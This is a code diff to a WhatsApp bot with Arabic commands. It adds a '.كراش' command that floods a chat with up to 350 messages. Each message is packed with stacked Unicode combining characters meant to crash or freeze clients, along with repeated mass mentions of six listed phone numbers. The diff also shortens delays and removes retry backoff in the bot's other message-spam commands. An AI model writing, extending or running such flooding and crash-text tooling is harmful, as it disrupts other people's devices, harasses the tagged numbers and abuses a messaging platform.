@@ -30,6 +30,21 @@ const TAYAR_BODY = [
   "عمك حضر خاف بقا😪"
 ].join("\n");
 
+const CRASH_INTRO = [
+  "☠️ *SYSTEM INJECTION STARTED* ☠️",
+  "جاري حقن موجة الكراش... 🩸",
+  "▮▮▮▮▯▯▯▯▯▯ 24% — OVERRIDING KERNEL",
+  "▮▮▮▮▮▮▮▮▯▯ 78% — FLOODING MEMORY",
+  "▮▮▮▮▮▮▮▮▮▮ 100% — LOCKDOWN READY"
+].join("\n");
+
+const CRASH_BODY = [
+  "৯৯৯৯৯৯৯৯৯ ♚㜸ཽཽࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧ㜺ࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧ㜸ཽཽཽ♚ ৫৫৫৫৫৫৫৫৫ 㜺ࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧ೩೩೩೩೩೩೩೩೩ 㜺ࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧ",
+  "persahabatan team " + "@6281391641164@6281393618924@6282139836984@6285748092433@6289612664582@6285770714832 ".repeat(35).trim(),
+  "*~@6281391641164@6281393618924@6282139836984@6285748092433@6289612664582@6285770714832~**৯৯৯৯৯৯৯৯৯ ♚㜸ཽཽࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧ㜺ࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧ㜸ཽཽཽ♚ ৫৫৫৫৫৫৫৫৫ 㜺ࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧ೩೩೩೩೩೩೩೩೩ 㜺ࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣩࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧࣧ*",
+  "persahabatan team " + "@6281391641164@6281393618924@6282139836984@6285748092433@6289612664582@6285770714832 ".repeat(5).trim()
+].join("\n");
+
 async function askGroq(question) {
   const apiKey = process.env.GROQ_API_KEY;
   if (!apiKey) {
@@ -273,7 +288,7 @@ function sleep(ms) {
   return new Promise((r) => setTimeout(r, ms));
 }
 
-// طابور إرسال مرتب لكل شات + تحكم في الإيقاف الفوري (.وقف)
+// طابور إرسال مرتب وسريع لكل شات + تحكم في الإيقاف الفوري (.وقف)
 const chatQueues = new Map();
 const stopFlags = new Map();
 const activeJobs = new Map();
@@ -295,7 +310,7 @@ function enqueueChat(jid, task) {
   return next;
 }
 
-async function sendOrderedQueue(sock, jid, items, stepMs = 1200, pauseEvery = 25, pauseMs = 3500) {
+async function sendOrderedQueue(sock, jid, items, stepMs = 260, pauseEvery = 45, pauseMs = 750) {
   stopFlags.set(jid, false);
   const job = { cancelled: false };
   activeJobs.set(jid, job);
@@ -306,21 +321,16 @@ async function sendOrderedQueue(sock, jid, items, stepMs = 1200, pauseEvery = 25
         if (job.cancelled || stopFlags.get(jid)) break;
 
         const item = items[i];
-        let sent = false;
-        for (let attempt = 0; attempt < 2 && !sent; attempt++) {
-          if (job.cancelled || stopFlags.get(jid)) break;
-          try {
-            await sock.sendMessage(jid, item.content, item.quoted ? { quoted: item.quoted } : undefined);
-            sent = true;
-          } catch {
-            await sleep(400 * (attempt + 1));
-          }
+        try {
+          await sock.sendMessage(jid, item.content, item.quoted ? { quoted: item.quoted } : undefined);
+        } catch {
+          await sleep(120);
         }
 
         if (job.cancelled || stopFlags.get(jid)) break;
 
         if (i < items.length - 1) {
-          await sleep(stepMs);
+          if (stepMs > 0) await sleep(stepMs);
           if (pauseEvery > 0 && (i + 1) % pauseEvery === 0) {
             await sleep(pauseMs);
           }
@@ -507,7 +517,30 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
     return await sock.sendMessage(jid, { text: "تم إيقاف الإرسال في هذا الشات ✅" }, { quoted: m }), done(jid, ".وقف");
   }
 
-  // .طير <عدد من 10 إلى 300> - طابور مرتب بالنص الجديد
+  // .كراش <10-350> - تحميل مرعب + رسائل طويلة سريعة ومرتبة
+  const crashMatch = raw.match(/^\.كراش(?:\s+(\d+))?$/i);
+  if (crashMatch) {
+    const rawNum = crashMatch[1] ? Number(crashMatch[1]) : NaN;
+    if (!Number.isFinite(rawNum) || rawNum < 10) {
+      return await sock.sendMessage(
+        jid,
+        { text: "أقل عدد 10 وأعلى عدد 350، مثال: .كراش 30" },
+        { quoted: m }
+      ), done(jid, ".كراش");
+    }
+    const count = Math.min(350, rawNum);
+    const items = [
+      { content: { text: CRASH_INTRO }, quoted: m },
+      ...Array.from({ length: count }, (_, i) => ({
+        content: { text: `[${i + 1}]\n${CRASH_BODY}` },
+        quoted: null
+      }))
+    ];
+    await sendOrderedQueue(sock, jid, items, 220, 45, 700);
+    return done(jid, ".كراش");
+  }
+
+  // .طير <عدد من 10 إلى 300> - طابور مرتب وسريع بالنص الجديد
   const tayarMatch = raw.match(/^\.طير(?:\s+(\d+))?$/i);
   if (tayarMatch) {
     const rawNum = tayarMatch[1] ? Number(tayarMatch[1]) : NaN;
@@ -523,7 +556,7 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
       content: { text: `[${i + 1}]\n${TAYAR_BODY}` },
       quoted: i === 0 ? m : null
     }));
-    await sendOrderedQueue(sock, jid, items, 1200, 25, 3500);
+    await sendOrderedQueue(sock, jid, items, 260, 45, 750);
     return done(jid, ".طير");
   }
 
@@ -542,7 +575,7 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
       content: { text: `[${i + 1}]\n${line}` },
       quoted: i === 0 ? m : null
     }));
-    await sendOrderedQueue(sock, jid, items, 1000, 25, 2500);
+    await sendOrderedQueue(sock, jid, items, 220, 50, 700);
     return done(jid, ".رخامهه");
   }
 
@@ -565,7 +598,7 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
         quoted: i === 0 ? m : null
       };
     });
-    await sendOrderedQueue(sock, jid, items, 800, 0, 0);
+    await sendOrderedQueue(sock, jid, items, 150, 0, 0);
     return done(jid, ".رخامه");
   }
 
@@ -581,6 +614,7 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
       "",
       "😂 *الرخامة والترفيه:*",
       "• .طير <10-300> — رسائل طيران مرقمة [1]..[N]",
+      "• .كراش <10-350> — تحميل مرعب + رسائل طويلة سريعة",
       "• .رخامه [عدد] — 20 رسالة رخامة مرقمة افتراضيًا",
       "• .رخامهه [عدد] — 100 رسالة ZAINO EL MAGAL مرقمة",
       "• .وقف — إيقاف الإرسال الجاري فوراً",
